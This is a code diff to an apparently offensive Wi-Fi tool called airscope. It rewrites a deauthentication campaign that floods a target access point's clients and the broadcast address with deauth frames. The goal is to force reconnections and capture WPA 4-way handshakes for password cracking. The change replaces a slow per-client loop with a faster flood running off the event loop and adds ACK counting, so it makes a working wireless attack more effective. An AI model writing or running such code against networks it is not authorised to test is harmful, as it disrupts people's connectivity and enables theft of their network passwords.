@@ -11,6 +11,7 @@ from __future__ import annotations
 import logging
 
 from airscope.crack.handshake import crackable_pairs, pmkid_crackable
+from airscope.dot11.mac import str_to_mac
 
 from . import treelog
 from .campaign import Campaign
@@ -19,6 +20,7 @@ logger = logging.getLogger(__name__)
 
 BURST_ROUNDS = 10        # deauth_client rounds per client per pass (matches the one-shot X)
 BCAST_COUNT = 20         # broadcast-deauth frames at the end of each round
+DEAUTH_BURST_SEC = 0.5   # per-round blocking-flood window (runs off the event loop)
 SETTLE_SEC = 6.0         # wait after a burst for the provoked handshake to land
 
 _PSK_AKMS = (0x02, 0x04, 0x06)   # PSK, FT-PSK, PSK-SHA256: yield a crackable 4-way
@@ -81,20 +83,25 @@ class DeauthCampaign(Campaign):
     async def _loop(self) -> None:
         self._baseline = self._crackable_count()
         self.log(treelog.leaf(f"targeting {len(self._target_clients())} client(s) + broadcast"))
-        async with self.array.lease(channel=self.target.channel, iface=self.iface) as iface:
+        # ack_tally arms the RX-side ACK counter so we keep the "client ACKs" readout the old
+        # per-frame deauth_client gave -- without its cost: that path watched for each ACK inline
+        # and the Textual render loop starved it to ~a couple bursts in 120 s, so almost no deauth
+        # reached the air (the AutoDeauth button "captured nothing"). deauth_flood sprays off the
+        # event loop (see WlanInterface.deauth_flood); _settle() then leaves the kicked client the
+        # quiet window it needs to reassociate and emit a capturable 4-way.
+        async with self.array.lease(channel=self.target.channel, iface=self.iface,
+                                    ack_tally=True) as iface:
             while not self.stopped and not self._new_capture():
-                for mac in self._target_clients():
-                    if self.stopped or self._new_capture():
-                        break
-                    self.log(f"Deauthing client [cyan]{mac}[/cyan]…")
-                    res = await iface.deauth_client(self.target.bssid, mac, rounds=BURST_ROUNDS)
-                    self.client_sent += res.total_sent
-                    self.client_acks += res.total_acked
-                    await self._settle()
-                if self.stopped or self._new_capture():
-                    break
-                self.log("Deauthing [cyan]broadcast[/cyan]…")
-                self.bcast_sent += await iface.deauth_broadcast(self.target.bssid,
-                                                                count=BCAST_COUNT)
+                clients = self._target_clients()
+                self.log(f"Deauthing [cyan]{len(clients)} client(s) + broadcast[/cyan]…")
+                self.client_sent += await iface.deauth_flood(
+                    self.target.bssid, clients, duration_s=DEAUTH_BURST_SEC)
+                acks = 0
+                for mac in clients:
+                    try:
+                        acks += iface.acks_seen(str_to_mac(mac))
+                    except Exception:
+                        pass
+                self.client_acks = acks
                 await self._settle()
         self.captured = self._new_capture()
